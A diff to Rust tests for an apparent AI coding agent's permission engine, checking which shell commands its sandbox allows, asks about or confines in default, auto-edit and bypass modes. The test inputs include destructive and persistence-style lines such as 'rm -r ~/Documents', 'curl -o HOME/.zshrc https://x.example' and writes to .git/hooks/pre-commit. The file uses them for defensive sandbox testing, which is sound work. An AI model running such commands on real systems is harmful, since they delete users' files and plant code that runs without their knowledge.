@@ -11,7 +11,7 @@ use std::{
 use blinkcode_config::{Behavior, Level, Origin};
 use blinkcode_permissions::{
     Action::{self, Allow, Ask, Deny},
-    Call, Evaluation, Hold, PermissionEngine, PolicyFile, RuleSet, Sandbox, Shell,
+    Call, Evaluation, Hold, PermissionEngine, Places, PolicyFile, RuleSet, Sandbox, Shell,
 };
 use blinkcode_protocol::{
     Access, AnsweredBy,
@@ -609,7 +609,7 @@ fn a_project_among_temporary_files() {
     let folder = tempfile::tempdir().unwrap();
     let root = folder.path().join("app");
     std::fs::create_dir(&root).unwrap();
-    let places = blinkcode_permissions::Places::new(&root, None);
+    let places = Places::new(&root, None);
     let engine = PermissionEngine::new(RuleSet::new(), places)
         .with_sandbox(Sandbox { works: true, ..Sandbox::default() });
     for (path, wanted) in [(root.join("a.txt"), Ask), (folder.path().join("b.txt"), Allow)] {
@@ -865,23 +865,30 @@ fn the_sandbox_and_the_way_out_of_it() {
     assert_eq!(got(&asks, Default, "./evil"), (Ask, inside()));
     assert_eq!(got(&asks, Auto, "./evil"), (Allow, inside()));
 
-    // In `bypass` nobody said yes to a place, so the sandbox opens none. What needs one fails,
+    // In `bypass` the sandbox stays, and opens what a line names, as after a yes. What destroys fails at first,
     // comes back with a reason, and `bypass` answers that.
     let engine = with(&[], on());
     std::fs::create_dir_all(world.home.join("Documents")).unwrap();
     for line in [
         "rm -r ~/Documents",
-        "echo x >> ~/.zshrc",
-        "echo x > .git/hooks/pre-commit",
-        "echo x > .git/commondir",
         "ln -s ~/Documents k",
         "docker ps; rm -r ~/Documents",
         "curl -O https://x.example; rm -r ~/Documents",
-        "curl -o HOME/.zshrc https://x.example",
         "docker ps; echo x > a.txt",
         "docker ps; ./evil",
     ] {
         assert_eq!(got(&engine, Bypass, line), (Allow, inside()), "{line}");
+    }
+    for (line, place) in [
+        ("echo x >> ~/.zshrc", world.home.join(".zshrc")),
+        ("echo x >> ~/.zshrc; rm -r ~/Documents", world.home.join(".zshrc")),
+        ("echo x > .git/hooks/pre-commit", world.root.join(".git/hooks/pre-commit")),
+        ("curl -o HOME/.zshrc https://x.example", world.home.join(".zshrc")),
+    ] {
+        let Some(Hold::Sandbox { also_writable, .. }) = got(&engine, Bypass, line).1 else {
+            panic!("{line}")
+        };
+        assert_eq!(also_writable, [place], "{line}");
     }
     assert_eq!(got(&engine, Bypass, "docker ps | grep web"), (Allow, Some(Hold::Outside)));
     assert_eq!(leave(&engine, Bypass, "docker ps; ./evil").hold, Some(Hold::Outside));
@@ -1236,4 +1243,93 @@ fn the_strictest_reason_says_who_may_answer() {
     let world_open = world.engine(RuleSet::new(), false);
     let got = world.run(&world_open, AcceptEdits, "cp README.md .git/hooks/pre-commit");
     assert_eq!((got.action, got.answered_by), (Ask, AnsweredBy::Hook), "{}", got.reason);
+}
+
+/// Somebody starts in their home folder. It counts as the project for reading and for our own tools, and a
+/// command changes nothing there without a yes, which opens that place alone.
+#[cfg(unix)]
+#[test]
+fn a_home_folder_is_no_project_for_commands() {
+    let world = World::new();
+    let home = &world.home;
+    let places = Places::new(home, Some(home.clone())).with_wide(std::slice::from_ref(home));
+    let engine = |places: Places| {
+        PermissionEngine::new(RuleSet::new(), places)
+            .with_sandbox(Sandbox { works: true, ..Sandbox::default() })
+    };
+    let here = engine(places.clone());
+    let run = |engine: &PermissionEngine, mode, line: &str| world.run_in(engine, mode, line, home);
+    for mode in [Default, AcceptEdits] {
+        for (line, place) in [
+            ("echo x > new.txt", "new.txt"),
+            ("touch code/a/b", "code/a/b"),
+            ("cp notes.txt bin/git", "bin/git"),
+            ("rm notes.txt", "notes.txt"),
+            ("sed -i s/x/y/ notes.txt", "notes.txt"),
+        ] {
+            let got = run(&here, mode, line);
+            let why = format!("changes ~/{place}, and in ~ no command changes anything without your yes");
+            assert!(got.action == Ask && got.reason.ends_with(&why), "{mode:?} {line}: {got:?}");
+            let opened = Hold::Sandbox { also_writable: vec![home.join(place)] };
+            assert_eq!(got.hold, Some(opened), "{line}: a yes is for this place");
+            let offered = got.offer.map(|offer| offer.rule).unwrap_or_default();
+            assert!(offered.is_empty() || offered.ends_with(&format!("{place})")), "{line}: {offered}");
+        }
+        // An empty file stands there before the command starts. `cp -n` would leave it at that, and say nothing.
+        for (line, is_file) in [
+            ("cp notes.txt new", true),
+            ("cp -pv notes.txt new", true),
+            ("touch -- new", true),
+            ("echo x | tee -a new", true),
+            ("cp -n notes.txt new", false),
+            ("cp -u notes.txt new", false),
+            ("cp -pn notes.txt new", false),
+            ("cp --update=none notes.txt new", false),
+            ("cp -b notes.txt new", false),
+            ("cp -l notes.txt new", false),
+            ("cp -r notes.txt new", false),
+            ("touch -c new", false),
+            ("touch -a new", false),
+            ("mkdir new", false),
+        ] {
+            let Some(Hold::Sandbox { also_writable }) = run(&here, mode, line).hold else { panic!("{line}") };
+            let [place] = &*also_writable else { panic!("{line}: {also_writable:?}") };
+            // A path that ends with `/` is a folder, and no file is put there for it.
+            assert_eq!(!place.as_os_str().as_encoded_bytes().ends_with(b"/"), is_file, "{line}");
+        }
+        for line in ["cat notes.txt", "ls", "echo x > /tmp/x", "sh build.sh"] {
+            assert_eq!(run(&here, mode, line).action, Allow, "{mode:?} {line}: the sandbox holds it");
+        }
+    }
+    // Full access: the place that a command names is open as after a yes, and the rest stays shut.
+    for (line, open) in [("echo x > bin/git", vec![home.join("bin/git")]), ("sh build.sh", vec![])] {
+        let got = run(&here, Bypass, line);
+        let Some(Hold::Sandbox { also_writable, .. }) = got.hold else { panic!("{line}") };
+        assert_eq!((got.action, also_writable), (Allow, open), "{line}");
+    }
+    // Our own tools show the change and take it back, so they ask as everywhere.
+    let file = [home.join("new.txt")];
+    assert_eq!(touch(&here, "Write", AcceptEdits, &file[0]).action, Allow);
+    assert_eq!(touch(&here, "Write", Default, &file[0]).reason, "This mode asks before changing files");
+    // A project in there that was added, and the worktree of an agent, are open.
+    let added = engine(places.with_folder(home.join("code/a")));
+    assert_eq!(run(&added, AcceptEdits, "touch code/a/b").action, Allow);
+    assert_eq!(run(&added, AcceptEdits, "touch code/b").action, Ask);
+    assert_eq!(run(&here.in_folder(home.join("tree")), AcceptEdits, "touch tree/x").action, Allow);
+}
+
+/// Whoever starts at the top of the disk has the temporary folders in there too.
+#[cfg(unix)]
+#[test]
+fn from_the_top_of_the_disk_only_temporary_files_are_free() {
+    let world = World::new();
+    let top = PathBuf::from("/");
+    let places = Places::new(&top, Some(world.home.clone())).with_wide(std::slice::from_ref(&top));
+    let engine = PermissionEngine::new(RuleSet::new(), places)
+        .with_sandbox(Sandbox { works: true, ..Sandbox::default() });
+    let run = |line: &str| world.run_in(&engine, AcceptEdits, line, &top);
+    assert_eq!(run("echo x > /tmp/x").action, Allow);
+    let got = run("echo x > /srv/x");
+    let why = "changes /srv/x, and in / no command changes anything without your yes";
+    assert!(got.action == Ask && got.reason.ends_with(why), "{got:?}");
 }
